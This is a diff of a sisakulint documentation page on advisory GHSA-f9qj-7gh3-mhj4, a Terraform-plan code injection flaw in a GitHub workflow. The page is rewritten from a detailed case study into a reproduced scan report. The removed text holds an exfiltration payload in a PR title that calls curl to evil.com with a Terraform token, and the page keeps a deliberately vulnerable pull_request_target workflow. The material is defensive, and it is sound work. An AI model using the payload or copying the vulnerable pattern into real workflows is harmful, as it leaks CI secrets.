@@ -3,49 +3,29 @@ title: "GHSA-f9qj-7gh3-mhj4"
 weight: 18
 ---
 
-# GHSA-f9qj-7gh3-mhj4: RCE via Terraform Plan with PR Input in kartverket/github-workflows
+# GHSA-f9qj-7gh3-mhj4
 
-## Summary
+## Advisory
 
-| Field | Value |
-|-------|-------|
-| **Advisory ID** | GHSA-f9qj-7gh3-mhj4 |
-| **Package** | kartverket/github-workflows |
-| **Severity** | High (CVSS 8.8) |
-| **Vulnerability Type** | Code Injection (CWE-94) |
-| **CVE** | CVE-2022-39326 |
-| **Affected Versions** | < v2.7.5 |
-| **Fixed Version** | v2.7.5 |
-| **Published** | 2022-10-19 |
-| **Advisory URL** | https://github.com/advisories/GHSA-f9qj-7gh3-mhj4 |
+The run-terraform reusable workflow processed attacker-influenced Terraform plan output in a JavaScript context. A malicious pull request could turn that data into executable JavaScript.
 
-## Vulnerability Description
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-f9qj-7gh3-mhj4) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
 
-The `kartverket/github-workflows` repository's `run-terraform` reusable workflow is vulnerable to arbitrary JavaScript code execution. A malicious actor can send a pull request with a crafted payload that leads to code injection during the `terraform plan` operation.
+| Field | Advisory record |
+|---|---|
+| CVE | CVE-2022-39326 |
+| Advisory severity | high |
+| Database publication | 2022-10-19 |
 
-**Technical Root Cause:** The vulnerability occurs in how Terraform plan output is processed and posted as PR comments. The workflow fails to sanitize JavaScript template string symbols (`${}`) from Terraform output before displaying it in GitHub Actions. When this output is used in workflow contexts, these template literals can be interpreted as executable code rather than plain text.
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `kartverket/github-workflows` | `< 2.7.5` | `2.7.5` |
 
-Additionally, the workflow may use pull request metadata (title, body) directly in Terraform commands or shell scripts without proper sanitization. The affected workflows use the `pull_request_target` trigger, which provides:
-- Write access to the repository
-- Access to repository secrets
-- Execution in the context of the base branch
+## Documentation example
 
-**Attack Vectors:**
-1. Malicious Terraform plan output containing `${}` template strings
-2. PR metadata (title/body) used directly in shell variable assignments or Terraform variables
-3. Untrusted input passed to command-line parameters without environment variable isolation
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-### Attack Scenario
-
-1. Attacker opens a pull request with malicious title: ``Fix bug"; curl http://evil.com/steal?token=$TF_API_TOKEN #``
-2. The `pull_request_target` workflow triggers
-3. PR title is used in Terraform command: `terraform plan -var="comment=$PR_TITLE"`
-4. The shell interprets the double-quote and semicolon
-5. Injected `curl` command executes with access to Terraform secrets
-6. API tokens, cloud credentials, or other secrets are exfiltrated
-
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -83,165 +63,52 @@ jobs:
           COMMENT="## Terraform Plan\n\nPR: ${{ github.event.pull_request.title }}\n\n$PLAN_OUTPUT"
           echo "$COMMENT"
 ```
+<!-- sisakulint-case-example:end -->
 
-### Why This is Vulnerable
+## Reproduced result with v0.4.2
 
-- PR title and body are attacker-controlled
-- Direct substitution allows shell metacharacter injection
-- Terraform variables can contain command substitution syntax
-- `pull_request_target` provides access to sensitive secrets
-- No validation or sanitization of PR metadata
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-## Safe Pattern
-
-```yaml
-on:
-  pull_request_target:
-    types: [opened, synchronize]
-
-jobs:
-  terraform-plan:
-    runs-on: ubuntu-latest
-    permissions:
-      contents: read
-      pull-requests: write
-    steps:
-      - uses: actions/checkout@v4
-        with:
-          ref: ${{ github.event.pull_request.head.sha }}
-
-      - name: Setup Terraform
-        uses: hashicorp/setup-terraform@v3
-
-      - name: Terraform Plan
-        env:
-          PR_TITLE: ${{ github.event.pull_request.title }}
-          PR_BODY: ${{ github.event.pull_request.body }}
-        run: |
-          # Safe: Use environment variables
-          # Avoid using PR content in terraform commands
-          terraform plan -out=tfplan
-
-          echo "Planning changes for PR"
-
-      - name: Comment on PR
-        env:
-          PR_TITLE: ${{ github.event.pull_request.title }}
-        run: |
-          # Safe: Use environment variable
-          PLAN_OUTPUT=$(terraform show -no-color tfplan)
-
-          echo "## Terraform Plan"
-          echo ""
-          echo "PR Title: $PR_TITLE"
-          echo ""
-          echo "$PLAN_OUTPUT"
+```sh
+sisakulint --root example-root --format json
 ```
 
-### Why This is Safe
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [code-injection]({{< ref "docs/rules/code-injection.md" >}}) · `controlled` | conditional | critical | 23:24, 22:25, 34:49 |
+| [commit-sha]({{< ref "docs/rules/commit-sha.md" >}}) · `unpinned` | confirmed | high | 12:32, 17:41 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | conditional | high | 7:5 |
 
-- Environment variables prevent command injection
-- PR content is not passed to Terraform commands as variables
-- GitHub Actions runtime handles escaping
-- Separation of untrusted data from command parameters
-- Output is generated without incorporating raw PR content
+Exit code: **3**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-## Detection in sisakulint
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-### Expected Rules
+- `{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}`
 
-- **CodeInjectionCriticalRule** - Should detect usage of `github.event.pull_request.title`, `github.event.pull_request.body` in shell commands
-- **ArgumentInjectionCriticalRule** - Should detect untrusted input passed as command arguments
+### Quality results
 
-### Detection Result
+| Reported kind | Certainty | Locations |
+|---|---|---|
+| [dependabot-github-actions]({{< ref "docs/rules/dependabot-github-actions.md" >}}) · `no-update-tool` | confirmed | 12:32 |
 
-```
-script/actions/advisory/GHSA-f9qj-7gh3-mhj4-vulnerable.yaml:23:16: checking out untrusted code from pull request in workflow with privileged trigger 'pull_request_target' (line 10). This allows potentially malicious code from external contributors to execute with access to repository secrets. Use 'pull_request' trigger instead, or avoid checking out PR code when using 'pull_request_target'. See https://gh-intel.github.io/lint/docs/rules/untrustedcheckout/ for more details [untrusted-checkout]
-script/actions/advisory/GHSA-f9qj-7gh3-mhj4-vulnerable.yaml:32:24: code injection (critical): "github.event.pull_request.title" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-f9qj-7gh3-mhj4-vulnerable.yaml:33:23: code injection (critical): "github.event.pull_request.body" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-script/actions/advisory/GHSA-f9qj-7gh3-mhj4-vulnerable.yaml:45:48: code injection (critical): "github.event.pull_request.title" is potentially untrusted and used in a workflow with privileged triggers. Avoid using it directly in inline scripts. Instead, pass it through an environment variable. See https://gh-intel.github.io/lint/docs/rules/codeinjectioncritical/ [code-injection-critical]
-```
+These have no security severity and set no exit-code bit. The empty example directory contains no Dependabot or Renovate configuration, so update-tool findings describe that fixture, not the original project.
 
-### Analysis
+## Relationship to the advisory
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | CodeInjectionCriticalRule | Yes |
-| Yes | UntrustedCheckoutRule | Yes |
+[code-injection]({{< ref "docs/rules/code-injection.md" >}}) reports direct source interpolation it can analyze. An unknown third-party action output can instead be inconclusive (the `step-output-remote-action` form). The scanner must not be described as proving every producer-to-consumer taint path.
 
-sisakulint successfully detected all code injection vulnerabilities:
-- Line 32: Direct usage of `github.event.pull_request.title` in shell variable assignment
-- Line 33: Direct usage of `github.event.pull_request.body` in shell variable assignment
-- Line 45: Direct usage of `github.event.pull_request.title` in string concatenation
-- Line 23: Untrusted checkout with `pull_request_target` trigger
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
 
-The detection correctly identifies these as **critical** vulnerabilities because they occur in a workflow with `pull_request_target` trigger, which grants elevated privileges and access to secrets.
+## Remediation
 
-Test files:
-- Vulnerable: `/Users/atsushi.sada/go/src/github.com/gh-intel/sisakulint/script/actions/advisory/GHSA-f9qj-7gh3-mhj4-vulnerable.yaml`
-- Safe: `/Users/atsushi.sada/go/src/github.com/gh-intel/sisakulint/script/actions/advisory/GHSA-f9qj-7gh3-mhj4-safe.yaml`
+Upgrade the reusable workflow. Keep plan output as data instead of inserting it into JavaScript source; inspect both the producer of the output and the consuming github-script step.
 
-### Verification Command
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
 
-```bash
-sisakulint script/actions/advisory/GHSA-f9qj-7gh3-mhj4-vulnerable.yaml
-sisakulint script/actions/advisory/GHSA-f9qj-7gh3-mhj4-safe.yaml
-```
+## Sources and reproducibility
 
-## Mitigation Strategies
-
-1. **Use Environment Variables** (Critical)
-   - Always pass PR metadata through environment variables
-   - Never use PR title/body directly in command arguments
-
-2. **Avoid Using PR Content in Commands**
-   - Don't pass PR metadata to Terraform variables
-   - Don't use PR content in command-line parameters
-   - Use PR number or SHA for identification instead
-
-3. **Input Validation**
-   - Validate PR title/body format
-   - Reject PRs with suspicious characters
-   - Use allowlists for acceptable characters
-
-4. **Separate Workflows**
-   - Use untrusted `pull_request` workflow for validation
-   - Use trusted workflow only for post-merge operations
-   - Pass minimal data between workflows
-
-5. **Terraform-Specific Mitigations**
-   - Use `.tfvars` files instead of command-line variables
-   - Validate all variables in Terraform code
-   - Use `terraform validate` before `plan`
-
-6. **Least Privilege**
-   - Minimize secrets available to PR workflows
-   - Use read-only tokens when possible
-   - Implement secret scanning on outputs
-
-## Additional Context
-
-This vulnerability pattern is common in Infrastructure-as-Code (IaC) workflows where:
-- Terraform/CloudFormation commands accept variables
-- PR metadata is used for audit trails or comments
-- Workflows need to post results back to PRs
-
-The vulnerability extends beyond Terraform to any IaC tool that accepts command-line parameters derived from untrusted input.
-
-## References
-
-### GitHub Links
-- GitHub Advisory: https://github.com/advisories/GHSA-f9qj-7gh3-mhj4
-- Repository: https://github.com/kartverket/github-workflows
-- Repository Security Advisory: https://github.com/kartverket/github-workflows/security/advisories/GHSA-f9qj-7gh3-mhj4
-- Patch Pull Request: https://github.com/kartverket/github-workflows/pull/19
-- Release: https://github.com/kartverket/github-workflows/releases/tag/v2.7.5
-
-### External References
-- CVE-2022-39326: https://nvd.nist.gov/vuln/detail/CVE-2022-39326
-- CWE-94: Improper Control of Generation of Code ('Code Injection')
-- GitHub Actions: Deprecated set-output command migration
-
-### Related sisakulint Rules
-- [Code Injection Rule]({{< ref "../rules/codeinjectioncritical.md" >}})
-- [Argument Injection Rule]({{< ref "../rules/argumentinjection.md" >}})
+- [Primary advisory](https://github.com/advisories/GHSA-f9qj-7gh3-mhj4)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
